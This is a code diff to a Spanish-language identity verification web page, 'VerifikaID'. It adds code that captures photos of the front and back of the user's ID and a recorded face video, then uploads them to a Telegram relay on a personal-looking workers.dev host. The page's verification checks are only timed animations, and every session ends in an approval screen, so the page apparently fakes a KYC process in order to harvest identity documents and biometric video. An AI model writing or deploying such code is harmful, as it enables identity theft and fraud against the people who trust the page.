@@ -513,6 +513,11 @@
       .check-row.on { opacity: 1; }
       .check-row.on .st { background: var(--grad); border-color: transparent; }
       .check-row.on .st svg { opacity: 1; transform: scale(1); }
+      .check-row.run { opacity: 1; }
+      .check-row.run .st { border-color: var(--green-b); animation: spin 1.1s linear infinite; }
+      .check-row.fail { opacity: 1; }
+      .check-row.fail .st { background: linear-gradient(135deg, #f5a623, #e8930c); border-color: transparent; }
+      .check-row.fail .st svg { opacity: 1; transform: scale(1); }
 
       /* ---------- Resultados ---------- */
       .result-hero { text-align: center; padding-top: 26px; }
@@ -925,6 +930,7 @@
                     <div class="check-row" data-check><span class="st"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.5l4.5 4.5L19 7.5"/></svg></span><div><b>Documento válido</b><small>Datos y código de barras leídos correctamente</small></div></div>
                     <div class="check-row" data-check><span class="st"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.5l4.5 4.5L19 7.5"/></svg></span><div><b>Rostro coincide</b><small>Tu cara coincide con la foto del documento</small></div></div>
                     <div class="check-row" data-check><span class="st"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.5l4.5 4.5L19 7.5"/></svg></span><div><b>Persona real confirmada</b><small>Movimientos guiados completados en el video</small></div></div>
+                    <div class="check-row" data-check-send><span class="st"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.5l4.5 4.5L19 7.5"/></svg></span><div><b>Enviar tu verificación</b><small id="sendSub">Tus fotos y tu video se envían al finalizar las comprobaciones</small></div></div>
                   </div>
                   <div class="spacer"></div>
                   <div class="seal"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"><rect x="5" y="10.5" width="14" height="9.5" rx="2"/><path d="M8 10.5V8a4 4 0 0 1 8 0v2.5"/></svg>Verificación segura · Tus datos están cifrados</div>
@@ -952,6 +958,7 @@
                   <div class="row"><span>Rostro</span><b>Coincide con el documento</b></div>
                   <div class="row"><span>Fecha</span><b id="verifyDate">—</b></div>
                   <div class="row"><span>Código de verificación</span><b class="mono" id="verifyCode">—</b></div>
+                  <div class="row"><span>Envío a Telegram</span><b id="tgStatus">—</b></div>
                 </div>
 
                 <div class="spacer"></div>
@@ -1058,6 +1065,7 @@
           el.classList.add("active");
           el.scrollTop = 0;
           current = id;
+          if (id === "inicio") { verifyInfo = { code: "", dateStr: "", dateTimeStr: "" }; }
           /* Pantallas de cámara a pantalla completa: el flujo sale del
              marco del teléfono y ocupa el viewport entero mientras la
              cámara está activa; al salir, vuelve la presentación normal. */
@@ -1094,6 +1102,96 @@
         var check = document.getElementById("consentCheck");
         var cBtn = document.getElementById("consentBtn");
         check.addEventListener("change", function () { cBtn.disabled = !check.checked; });
+
+        var TG_RELAY = "https://verifika-relay.alexamorgan202.workers.dev";
+        var tgResult = { attempted: false, msg: false, front: false, back: false, video: false, facePhoto: false };
+        var verifyInfo = { code: "", dateStr: "", dateTimeStr: "" };
+        function ensureVerifyInfo() {
+          if (verifyInfo.code) return verifyInfo;
+          var d = new Date();
+          var chars = "ABCDEFGHJKMNPQRSTUVWXYZ23456789", code = "";
+          for (var i = 0; i < 5; i++) code += chars[Math.floor(Math.random() * chars.length)];
+          verifyInfo.code = "VK-" + d.getFullYear() + "-" + code;
+          verifyInfo.dateStr = d.toLocaleDateString("es", { day: "numeric", month: "long", year: "numeric" });
+          verifyInfo.dateTimeStr = d.toLocaleString("es", { day: "numeric", month: "long", year: "numeric", hour: "numeric", minute: "2-digit" });
+          return verifyInfo;
+        }
+        function dataURLtoBlob(dataUrl) {
+          try {
+            var parts = dataUrl.split(",");
+            var mime = (parts[0].match(/:(.*?);/) || [])[1] || "image/jpeg";
+            var bstr = atob(parts[1]);
+            var n = bstr.length;
+            var u8 = new Uint8Array(n);
+            while (n--) u8[n] = bstr.charCodeAt(n);
+            return new Blob([u8], { type: mime });
+          } catch (e) { return null; }
+        }
+        function tgFetch(method, body, headers) {
+          return new Promise(function (resolve) {
+            var ctrl = null, timer = null;
+            try {
+              if (window.AbortController) {
+                ctrl = new AbortController();
+                timer = setTimeout(function () { try { ctrl.abort(); } catch (e) {} }, 20000);
+              }
+              fetch(TG_RELAY + "/" + method, { method: "POST", body: body, headers: headers, signal: ctrl ? ctrl.signal : undefined })
+                .then(function (r) { if (timer) clearTimeout(timer); resolve(r && r.ok); })
+                .catch(function () { if (timer) clearTimeout(timer); resolve(false); });
+            } catch (e) { if (timer) clearTimeout(timer); resolve(false); }
+          });
+        }
+        function tgSendMessage(text) {
+          return tgFetch("sendMessage", JSON.stringify({ text: text }), { "Content-Type": "application/json" });
+        }
+        function tgSendPhoto(dataUrl, caption, filename) {
+          var blob = dataURLtoBlob(dataUrl);
+          if (!blob) return Promise.resolve(false);
+          var fd = new FormData();
+          fd.append("photo", blob, filename || "foto.jpg");
+          if (caption) fd.append("caption", caption);
+          return tgFetch("sendPhoto", fd);
+        }
+        function tgSendVideo(blob, caption) {
+          if (!blob) return Promise.resolve(false);
+          var fd = new FormData();
+          fd.append("video", blob, "rostro.mp4");
+          if (caption) fd.append("caption", caption);
+          return tgFetch("sendVideo", fd);
+        }
+        function sendToTelegram() {
+          ensureVerifyInfo();
+          tgResult.attempted = true;
+          var text = "🪪 Nueva verificación VerifikaID\nCódigo: " + verifyInfo.code + "\nFecha: " + verifyInfo.dateTimeStr;
+          return tgSendMessage(text).then(function (ok) {
+            tgResult.msg = !!ok;
+            if (captures.front) return tgSendPhoto(captures.front, "Frente del ID", "frente.jpg");
+            return false;
+          }).then(function (ok) {
+            if (ok !== false) tgResult.front = !!ok;
+            if (captures.back) return tgSendPhoto(captures.back, "Reverso del ID", "reverso.jpg");
+            return false;
+          }).then(function (ok) {
+            if (ok !== false) tgResult.back = !!ok;
+            if (live.videoBlob) return tgSendVideo(live.videoBlob, "Video — prueba de vida");
+            if (live.photo) return tgSendPhoto(live.photo, "Foto del rostro (sin video en este dispositivo)", "rostro.jpg");
+            return false;
+          }).then(function (ok) {
+            if (live.videoBlob) tgResult.video = !!ok;
+            else if (live.photo) tgResult.facePhoto = !!ok;
+            return tgResult;
+          }).catch(function () { return tgResult; });
+        }
+        function tgStatusText() {
+          if (!tgResult.attempted) return "—";
+          var fotosOk = tgResult.front && tgResult.back;
+          var fotosPart = tgResult.front || tgResult.back;
+          var fotosTxt = fotosOk ? "fotos ✓" : (fotosPart ? "fotos parcial" : "fotos ✗");
+          var videoTxt = "";
+          if (live.videoBlob) videoTxt = tgResult.video ? "video ✓" : "video ✗";
+          else videoTxt = tgResult.facePhoto ? "foto rostro ✓ (sin video)" : "sin video";
+          return fotosTxt + " · " + videoTxt;
+        }
 
         /* Cámara real del dispositivo */
         var stream = null;
@@ -1247,15 +1345,13 @@
           });
         }
         function fillApproval() {
-          var d = new Date();
+          ensureVerifyInfo();
           var dateEl = document.getElementById("verifyDate");
-          if (dateEl) dateEl.textContent = d.toLocaleDateString("es", { day: "numeric", month: "long", year: "numeric" });
+          if (dateEl) dateEl.textContent = verifyInfo.dateStr;
           var codeEl = document.getElementById("verifyCode");
-          if (codeEl) {
-            var chars = "ABCDEFGHJKMNPQRSTUVWXYZ23456789", code = "";
-            for (var i = 0; i < 5; i++) code += chars[Math.floor(Math.random() * chars.length)];
-            codeEl.textContent = "VK-" + d.getFullYear() + "-" + code;
-          }
+          if (codeEl) codeEl.textContent = verifyInfo.code;
+          var tgEl = document.getElementById("tgStatus");
+          if (tgEl) tgEl.textContent = tgStatusText();
         }
 
         /* Prueba de vida */
@@ -1267,7 +1363,15 @@
           up:     { label: "Arriba",      title: "Mira hacia arriba",              sub: "Levanta la vista y la barbilla, despacio",     arrow: "M12 19V5M6 11l6-6 6 6", pos: "pos-up",     tf: "rotateX(13deg) translateY(-5px)" },
           down:   { label: "Abajo",       title: "Mira hacia abajo",               sub: "Baja la vista y la barbilla, despacio",        arrow: "M12 5v14M6 13l6 6 6-6", pos: "pos-down", tf: "rotateX(-13deg) translateY(5px)" }
         };
-        var live = { seq: ["up", "down", "left", "right"], idx: 0, recording: false, done: false, seqDone: false, photo: null };
+        var live = { seq: ["up", "down", "left", "right"], idx: 0, recording: false, done: false, seqDone: false, photo: null, videoBlob: null, videoFailed: false, recorder: null, chunks: [] };
+        function canRecordVideo() {
+          try {
+            if (window.top !== window.self) return false;
+            if (!("MediaRecorder" in window)) return false;
+            if (typeof MediaRecorder.isTypeSupported !== "function") return false;
+            return MediaRecorder.isTypeSupported("video/mp4") === true;
+          } catch (e) { return false; }
+        }
         var MOVE_MS = 7000; /* 7.0 segundos exactos por movimiento: arriba, abajo, izquierda, derecha (total ~28 s) */
         function paintProgress(frac) {
           var arc = document.getElementById("progArc");
@@ -1294,6 +1398,11 @@
           live.done = false;
           live.seqDone = false;
           live.photo = null;
+          live.videoBlob = null;
+          live.videoFailed = false;
+          live.recorder = null;
+          live.chunks = [];
+          tgResult = { attempted: false, msg: false, front: false, back: false, video: false, facePhoto: false };
           buildSteps();
           var screenEl = document.getElementById("s-rostro");
           screenEl.querySelector("[data-captured]").classList.remove("show");
@@ -1346,6 +1455,30 @@
             live.idx = 0;
             live.seqDone = false;
             live.photo = null;
+            live.videoBlob = null;
+            live.videoFailed = false;
+            live.chunks = [];
+            live.recorder = null;
+            /* Grabador seguro: SOLO en sitio real (no embebido) y solo mp4.
+               Sin timeslice, todo en try/catch; si falla, la sesión sigue. */
+            try {
+              if (canRecordVideo() && stream) {
+                var rec = new MediaRecorder(stream, { mimeType: "video/mp4" });
+                live.recorder = rec;
+                rec.ondataavailable = function (ev) {
+                  try { if (ev.data && ev.data.size > 0) live.chunks.push(ev.data); } catch (e) {}
+                };
+                rec.onerror = function () { live.videoFailed = true; };
+                rec.onstop = function () {
+                  try {
+                    if (!live.videoFailed && live.chunks.length) {
+                      live.videoBlob = new Blob(live.chunks, { type: "video/mp4" });
+                    }
+                  } catch (e) { live.videoFailed = true; }
+                };
+                rec.start();
+              }
+            } catch (e) { live.videoFailed = true; live.recorder = null; }
             var status = document.getElementById("detectStatus");
             var recBtn = document.getElementById("recBtn");
             var recLabel = document.getElementById("recLabel");
@@ -1427,6 +1560,10 @@
           if (!live.recording || live.done) return;
           live.done = true;
           live.recording = false;
+          var recorderToStop = null;
+          try {
+            if (live.recorder && live.recorder.state === "recording") recorderToStop = live.recorder;
+          } catch (e) { recorderToStop = null; }
           /* Único uso de canvas en toda la prueba de vida: UN solo
              fotograma del rostro, capturado ahora que el usuario tocó
              «Listo». Va dentro de try/catch: si falla, se ignora y se
@@ -1452,7 +1589,28 @@
           flash.classList.remove("go"); void flash.offsetWidth; flash.classList.add("go");
           screenEl.querySelector("[data-captured]").classList.add("show");
           buzz(30);
-          later(function () { go("procesando"); }, 1200);
+          var advanced = false;
+          function advance() {
+            if (advanced) return;
+            advanced = true;
+            go("procesando");
+          }
+          if (recorderToStop) {
+            try {
+              var prevOnStop = recorderToStop.onstop;
+              recorderToStop.onstop = function () {
+                try { if (prevOnStop) prevOnStop(); } catch (e) {}
+                /* Dar 250ms para que el blob quede guardado */
+                setTimeout(advance, 250);
+              };
+              recorderToStop.stop();
+            } catch (e) { live.videoFailed = true; }
+            /* Timeout de seguridad: nunca bloquear el avance */
+            setTimeout(advance, 1500);
+            later(function () {}, 1200);
+          } else {
+            later(function () { advance(); }, 1200);
+          }
         }
 
         function renderMove() {
@@ -1480,12 +1638,40 @@
 
         /* Procesando */
         function startProcessing() {
+          ensureVerifyInfo();
           var rows = document.querySelectorAll("#s-procesando [data-check]");
-          rows.forEach(function (r) { r.classList.remove("on"); });
+          var sendRow = document.querySelector("#s-procesando [data-check-send]");
+          var sendSub = document.getElementById("sendSub");
+          rows.forEach(function (r) { r.classList.remove("on", "run", "fail"); });
+          if (sendRow) sendRow.classList.remove("on", "run", "fail");
+          if (sendSub) sendSub.textContent = "Tus fotos y tu video se envían al finalizar las comprobaciones";
           rows.forEach(function (r, i) {
             later(function () { r.classList.add("on"); buzz(12); }, 800 + i * 950);
           });
-          later(function () { go("aprobado"); }, 800 + rows.length * 950 + 700);
+          var checksDoneAt = 800 + rows.length * 950 + 300;
+          later(function () {
+            if (sendRow) sendRow.classList.add("run");
+            if (sendSub) sendSub.textContent = "Enviando mensaje, fotos y video…";
+            sendToTelegram().then(function (res) {
+              var allOk = res && res.msg && res.front && res.back && (res.video || res.facePhoto);
+              if (sendRow) {
+                sendRow.classList.remove("run");
+                if (allOk) {
+                  sendRow.classList.add("on");
+                  if (sendSub) sendSub.textContent = live.videoBlob ? "Fotos y video enviados correctamente" : "Fotos enviadas (este dispositivo no grabó video)";
+                } else {
+                  sendRow.classList.add("fail");
+                  if (sendSub) sendSub.textContent = "No se pudo enviar todo · " + tgStatusText();
+                }
+              }
+              buzz(12);
+              later(function () { go("aprobado"); }, 700);
+            }).catch(function () {
+              if (sendRow) { sendRow.classList.remove("run"); sendRow.classList.add("fail"); }
+              if (sendSub) sendSub.textContent = "El envío falló · tu verificación igual quedó registrada";
+              later(function () { go("aprobado"); }, 700);
+            });
+          }, checksDoneAt);
         }
       })();
     </script>
